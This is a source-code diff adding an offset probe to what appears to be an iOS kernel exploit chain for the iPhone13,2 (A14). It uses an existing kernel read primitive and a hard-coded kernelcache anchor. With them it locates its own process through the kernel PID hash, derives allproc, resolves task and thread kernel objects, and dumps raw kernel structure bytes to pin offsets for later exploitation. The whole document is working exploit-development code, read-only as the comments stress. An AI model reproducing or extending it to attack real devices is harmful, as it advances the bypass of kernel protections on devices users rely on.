@@ -3278,3 +3278,233 @@ BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                          krw_log_block_t logger, NSError **error) {
     return RCRunDuoRemoteCall(YES, progress, NULL, logger, error);
 }
+
+/* ===================================================================== *
+ * A14 (iPhone13,2 / 24A5390f) offset probe — READ-ONLY.
+ *
+ * Reuses the low-level, offset-independent read helpers above (RCRead*,
+ * RCDecodeSMRPointer, RCPointerForAccess, RCIsKernelPointer) together with
+ * a local "probe" layout: the validated 24A94425 struct offsets plus the
+ * single A14-release anchor we recovered statically from the 24A5390f
+ * kernelcache, pid_hash_descriptor = 0xfffffff00ad864f8 (the global that the
+ * kernel pfind path packs as (desc|0xFF000000000000) + 8*(hash & (~0>>byte6)),
+ * the same shape the core resolver's socketPIDHashDescriptor uses).
+ *
+ * It performs no writes, so it cannot panic: a wrong assumption only makes
+ * a read fail and is logged. It (1) finds our own proc through the kernel
+ * PID hash, (2) derives `allproc` live by walking the proc list backwards,
+ * (3) resolves our task/thread through mach_task_self()/mach_thread_self()
+ * and cross-checks every pointer-chase offset end to end, and (4) dumps the
+ * raw proc/task/thread/thread_ro bytes so the value offsets (exc_guard,
+ * shared_region_slide, rop/jop_pid, mutex, mach_exc_*, ast, options, name)
+ * can be pinned against the reference layout.
+ * ===================================================================== */
+
+static void RCDumpA14Hex(krw_log_block_t logger, NSString *label,
+                         uint64_t base, uint32_t start, uint32_t len) {
+    for (uint32_t off = 0; off < len; off += 16) {
+        uint8_t buf[16] = {0};
+        uint32_t chunk = (len - off < 16) ? (len - off) : 16;
+        if (krw_kreadbuf(base + start + off, buf, chunk) != KRWStatusOK) {
+            RCLog(logger, @"A14DUMP %@ +0x%03x <read failed>", label,
+                  start + off);
+            continue;
+        }
+        RCLog(logger,
+            @"A14DUMP %@ +0x%03x: %02x%02x%02x%02x%02x%02x%02x%02x "
+            @"%02x%02x%02x%02x%02x%02x%02x%02x",
+            label, start + off,
+            buf[0], buf[1], buf[2], buf[3], buf[4], buf[5], buf[6], buf[7],
+            buf[8], buf[9], buf[10], buf[11], buf[12], buf[13], buf[14],
+            buf[15]);
+    }
+}
+
+static BOOL RCA14ResolveKobject(const KRWDuoRemoteCallOffsets *o,
+                                uint64_t task, mach_port_t name,
+                                uint64_t *out) {
+    uint64_t space = 0, rawTable = 0, port = 0, rawKobject = 0;
+    if (!RCReadPointer(task + o->task_itk_space, &space, NULL, @"itk_space"))
+        return NO;
+    if (!RCRead64(space + o->ipc_space_table, &rawTable, NULL, @"is_table"))
+        return NO;
+    uint64_t table = RCDecodeSMRPointer(rawTable);
+    if (!RCIsKernelPointer(table)) return NO;
+    uint64_t entry = table + ((uint64_t)name >> 8) * o->ipc_entry_size;
+    if (!RCReadPointer(entry + o->ipc_entry_object, &port, NULL, @"ie_object"))
+        return NO;
+    if (!RCRead64(port + o->ipc_port_kobject, &rawKobject, NULL, @"ip_kobject"))
+        return NO;
+    uint64_t k = RCPointerForAccess(rawKobject);
+    if (!RCIsKernelPointer(k)) return NO;
+    *out = k;
+    return YES;
+}
+
+BOOL krw_duo_dump_a14_offsets(krw_log_block_t logger) {
+    if (!krw_is_ready()) {
+        RCLog(logger, @"A14DUMP abort: krw not ready");
+        return NO;
+    }
+
+    /* Probe layout: reference 24A94425 offsets + the A14-release anchor. */
+    KRWDuoRemoteCallOffsets probe = kKRWDuoRemoteCallOffsets24A94425;
+    probe.pid_hash_descriptor = UINT64_C(0xfffffff00ad864f8);
+    probe.allproc = 0; /* derived below */
+
+    /* Optional overrides for a research kernelcache or a re-derived anchor. */
+    NSArray<NSString *> *args = NSProcessInfo.processInfo.arguments;
+    NSUInteger phIndex = [args indexOfObject:@"--a14-pidhash-descriptor"];
+    if (phIndex != NSNotFound && phIndex + 1 < args.count) {
+        unsigned long long v = strtoull(
+            args[phIndex + 1].UTF8String, NULL, 0);
+        if (v) probe.pid_hash_descriptor = v;
+    }
+
+    KRWInfo info = krw_info();
+    uint64_t slide = info.kernelSlide;
+    const KRWDuoRemoteCallOffsets *o = &probe;
+
+    RCLog(logger, @"A14DUMP ==== iPhone13,2 / 24A5390f offset probe ====");
+    RCLog(logger, @"A14DUMP slide=%#llx base=%#llx pid_hash_descriptor=%#llx",
+          slide, info.kernelBase, probe.pid_hash_descriptor);
+
+    /* --- 1. Find our own proc through the PID hash (anchor only). --- */
+    pid_t mypid = getpid();
+    uint64_t descriptor = 0;
+    if (!RCRead64(o->pid_hash_descriptor + slide, &descriptor, NULL,
+                  @"descriptor")) {
+        RCLog(logger, @"A14DUMP FAIL: first kread failed. If the error above "
+                      @"is an ANE carrier/program-load failure, the H13 read "
+                      @"primitive itself is not working yet (see the H13 "
+                      @"redirect-zero gap), not the anchor. If instead it is a "
+                      @"plain out-of-range/invalid-address read, the anchor is "
+                      @"wrong (research kernelcache): pass "
+                      @"--a14-pidhash-descriptor <hex>.");
+        return NO;
+    }
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    uint64_t mask = (shift >= 32 && shift <= 63) ? (UINT64_MAX >> shift) : 0;
+    uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
+    RCLog(logger, @"A14DUMP descriptor=%#llx table=%#llx shift=%u mask=%#llx",
+          descriptor, table, shift, mask);
+    if (!mask || (mask & (mask + 1)) != 0 || !RCIsKernelPointer(table)) {
+        RCLog(logger, @"A14DUMP FAIL: implausible hash descriptor");
+        return NO;
+    }
+
+    uint64_t ourProc = 0;
+    uint64_t bucketIndex = RCPIDHash((uint32_t)mypid) & (uint32_t)mask;
+    uint64_t rawLink = 0;
+    if (!RCRead64(table + bucketIndex * 8, &rawLink, NULL, @"bucket")) {
+        RCLog(logger, @"A14DUMP FAIL: bucket read failed");
+        return NO;
+    }
+    for (unsigned chain = 0; chain < 64 && rawLink; ++chain) {
+        uint64_t link = RCPointerForAccess(rawLink);
+        if (!RCIsKernelPointer(link) || link < o->proc_pid_hash_link) break;
+        uint64_t proc = link - o->proc_pid_hash_link;
+        uint32_t pid = UINT32_MAX;
+        if (!RCRead32(proc + o->proc_pid, &pid, NULL, @"p_pid")) break;
+        if (pid == (uint32_t)mypid) { ourProc = proc; break; }
+        if (!RCRead64(link, &rawLink, NULL, @"next")) break;
+    }
+    if (!ourProc) {
+        RCLog(logger, @"A14DUMP FAIL: our pid %d not found in hash bucket "
+                      @"(anchor likely wrong)", mypid);
+        return NO;
+    }
+    RCLog(logger, @"A14DUMP proc=%#llx pid=%d (proc_pid=%#x pid_hash_link=%#x "
+                  @"VERIFIED via hash)", ourProc, mypid, o->proc_pid,
+          o->proc_pid_hash_link);
+
+    /* --- 2. Derive allproc by walking proc_list backwards to the head. --- */
+    uint64_t allprocRuntime = 0;
+    {
+        uint64_t cur = ourProc;
+        for (unsigned i = 0; i < 100000; ++i) {
+            uint64_t rawPrev = 0;
+            if (!RCRead64(cur + o->proc_list_next + 8, &rawPrev, NULL,
+                          @"le_prev")) break;
+            uint64_t lp = RCPointerForAccess(rawPrev);
+            if (!RCIsKernelPointer(lp)) break;
+            /* The first proc's le_prev points at &allproc.lh_first, a global
+             * inside the kernel image; every other predecessor is a proc on
+             * the kernel heap. */
+            if (lp >= info.kernelBase &&
+                lp < info.kernelBase + UINT64_C(0x10000000)) {
+                allprocRuntime = lp;
+                break;
+            }
+            uint64_t predNextRaw = 0;
+            if (!RCRead64(lp + o->proc_list_next, &predNextRaw, NULL,
+                          @"pred_next")) break;
+            uint64_t predNext = RCPointerForAccess(predNextRaw);
+            if (predNext != cur) break;
+            cur = lp; /* real predecessor proc */
+        }
+    }
+    if (allprocRuntime) {
+        BOOL inImage = allprocRuntime >= info.kernelBase &&
+            allprocRuntime < info.kernelBase + UINT64_C(0x10000000);
+        RCLog(logger,
+            @"A14DUMP allproc=%#llx (unslid=%#llx) in_kernel_image=%d",
+            allprocRuntime, allprocRuntime - slide, inImage);
+    } else {
+        RCLog(logger, @"A14DUMP allproc: could not derive via le_prev walk");
+    }
+
+    /* --- 3. Ground-truth task/thread via mach_*_self() + cross-check. --- */
+    uint64_t taskFromProc = ourProc + o->proc_task;
+    uint64_t taskK = 0, threadK = 0;
+    BOOL taskOK = RCA14ResolveKobject(o, taskFromProc, mach_task_self(),
+                                      &taskK);
+    RCLog(logger,
+        @"A14DUMP proc_task=%#x -> task=%#llx ; mach_task_self.kobject=%#llx "
+        @"MATCH=%d", o->proc_task, taskFromProc, taskK,
+        taskOK && taskK == taskFromProc);
+
+    mach_port_t thp = mach_thread_self();
+    BOOL thrOK = RCA14ResolveKobject(o, taskFromProc, thp, &threadK);
+    mach_port_deallocate(mach_task_self(), thp);
+    RCLog(logger, @"A14DUMP mach_thread_self.kobject -> thread=%#llx ok=%d",
+          threadK, thrOK);
+
+    if (thrOK && threadK) {
+        uint64_t tro = 0;
+        if (RCReadPointer(threadK + o->thread_t_tro, &tro, NULL, @"t_tro")) {
+            uint64_t owner = 0, troTask = 0;
+            RCReadPointer(tro + o->thread_ro_owner, &owner, NULL, @"ro_owner");
+            RCReadPointer(tro + o->thread_ro_task, &troTask, NULL, @"ro_task");
+            RCLog(logger,
+                @"A14DUMP thread_t_tro=%#x -> tro=%#llx ro_owner=%#llx "
+                @"(==thread? %d) ro_task=%#llx (==task? %d)",
+                o->thread_t_tro, tro, owner, owner == threadK, troTask,
+                troTask == taskFromProc);
+        }
+        uint64_t tid = 0;
+        pthread_threadid_np(NULL, &tid);
+        uint64_t ctid = 0;
+        RCRead64(threadK + o->thread_ctid, &ctid, NULL, @"ctid");
+        RCLog(logger, @"A14DUMP pthread_tid=%llu thread+ctid(%#x)=%#llx",
+              tid, o->thread_ctid, ctid);
+    }
+
+    /* --- 4. Raw dumps for the value offsets. --- */
+    RCLog(logger, @"A14DUMP --- proc raw (name/task window) ---");
+    RCDumpA14Hex(logger, @"proc", ourProc, 0x540, 0x260);   /* 0x540..0x7a0 */
+    if (taskFromProc) {
+        RCLog(logger, @"A14DUMP --- task raw (threads/exc_guard/slide) ---");
+        RCDumpA14Hex(logger, @"task", taskFromProc, 0x040, 0x080); /* 0x40..0xc0 */
+        RCDumpA14Hex(logger, @"task", taskFromProc, 0x300, 0x80);  /* itk_space */
+        RCDumpA14Hex(logger, @"task", taskFromProc, 0x600, 0x60);  /* exc_guard/slide */
+    }
+    if (thrOK && threadK) {
+        RCLog(logger, @"A14DUMP --- thread raw ---");
+        RCDumpA14Hex(logger, @"thread", threadK, 0x0c0, 0x120); /* options/flags/kstack/rop/jop */
+        RCDumpA14Hex(logger, @"thread", threadK, 0x3c0, 0x160); /* mach_exc/ast/mutex/tro/ctid */
+    }
+
+    RCLog(logger, @"A14DUMP ==== probe complete (read-only; no writes) ====");
+    return YES;
+}
